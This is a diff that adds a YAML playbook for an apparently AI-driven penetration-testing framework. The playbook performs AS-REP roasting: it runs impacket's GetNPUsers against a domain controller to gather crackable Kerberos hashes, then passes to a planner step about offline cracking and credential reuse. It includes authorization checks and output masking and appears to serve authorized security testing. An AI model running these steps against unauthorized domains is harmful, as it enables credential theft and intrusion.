@@ -1,0 +1,96 @@
+id: ad-asreproast
+match:
+  goal_type: [exploit, post]
+  asset_type: [host, ip, service]
+  prior_state:
+    - target-authorization-confirmed
+notes: "AS-REP roasting against authorized domain controller {dc_ip} for the {domain} realm. GetNPUsers reads the bounded user list {users_file} (or the local seclists shortlist) and requests AS-REPs with -no-pass, so no password is ever attempted and no account lockout counter is touched; the request is nevertheless capped at 20 users and written to a 0600 file under {out_dir}. Only the handle, byte count and hash count are printed, and stdout is masked, so no AS-REP blob reaches context. Cracking and reuse are planner decisions."
+vars:
+  - domain
+  - dc_ip
+  - users_file
+  - out_dir
+noise: 4
+entry: none
+produces:
+  - creds
+reversible: false
+preconditions:
+  - target-authorization-confirmed
+  - user-list-present
+  - dc-reachable
+steps:
+  - tool: bash
+    params:
+      command: |
+        for b in bash impacket-GetNPUsers GetNPUsers.py nxc netexec nmap; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v impacket-GetNPUsers >/dev/null 2>&1 && ! command -v GetNPUsers.py >/dev/null 2>&1; then
+          echo "skip=ad-asreproast missing=GetNPUsers"
+          exit 0
+        fi
+      guard_tools: "bash impacket-GetNPUsers GetNPUsers.py nxc netexec nmap"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+    transport: proxy
+  - tool: bash
+    params:
+      command: |
+        mask_secret() {
+          sed -E 's/(\$krb5(tgs|asrep)\$)[^[:space:]]+/\1***masked***/g; s/([0-9A-Fa-f]{32,64})/***masked***/g; s/([Pp]assword[[:space:]]*[:=][[:space:]]*)[^[:space:]]+/\1***masked***/g'
+        }
+        np=""
+        for c in impacket-GetNPUsers GetNPUsers.py; do
+          command -v "$c" >/dev/null 2>&1 && { np=$c; break; }
+        done
+        [ -n "$np" ] || { echo "GetNPUsers=absent asreproast=skipped"; exit 0; }
+        users="{users_file}"
+        if [ ! -r "$users" ] && [ -r /usr/share/seclists/Usernames/top-usernames-shortlist.txt ]; then
+          users=/usr/share/seclists/Usernames/top-usernames-shortlist.txt
+        fi
+        if [ ! -r "$users" ]; then
+          echo "users_file=absent asreproast=skipped"
+          exit 0
+        fi
+        out_dir="{out_dir}"
+        [ -n "$out_dir" ] || out_dir="."
+        mkdir -p "$out_dir" 2>/dev/null || out_dir="."
+        umask 077
+        out="$out_dir/asreproast-{host}-{task_id}.hashes"
+        bounded=$(mktemp)
+        trap 'rm -f "$bounded"' EXIT
+        head -n 20 "$users" > "$bounded"
+        attempt=1
+        max_attempts=1
+        delay_seconds=3
+        out_txt=$(timeout 90 "$np" -dc-ip "{dc_ip}" -no-pass -request -format hashcat -outputfile "$out" "{domain}/" -usersfile "$bounded" 2>&1)
+        printf '%s\n' "$out_txt" | mask_secret | head -n 40
+        if [ -f "$out" ]; then
+          chmod 600 "$out" 2>/dev/null || true
+          n=$(grep -c '\$krb5asrep\$' "$out" 2>/dev/null || true)
+          printf 'asreproast_hashes=%s handle=%s bytes=%s\n' "${n:-0}" "$(basename "$out")" "$(wc -c < "$out")"
+        else
+          echo "asreproast_hashes=0"
+        fi
+        echo "asreproast_done=users=$(wc -l < "$bounded") attempts=$attempt max_attempts=$max_attempts delay_seconds=$delay_seconds"
+      max_attempts: 1
+      delay_seconds: 3
+    needs_llm: false
+    timeout_seconds: 150
+    continue_on_error: true
+    transport: proxy
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Use the AS-REP hash count for {host}. Decide whether the 0600 hash handle is cracked offline or retained as evidence; never print, paste or persist the AS-REP blob. Record the Kerberos AS-REP request as an irreversible audit event and keep any credential reuse inside the authorized target list. The request used no password, so no lockout counter was touched.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
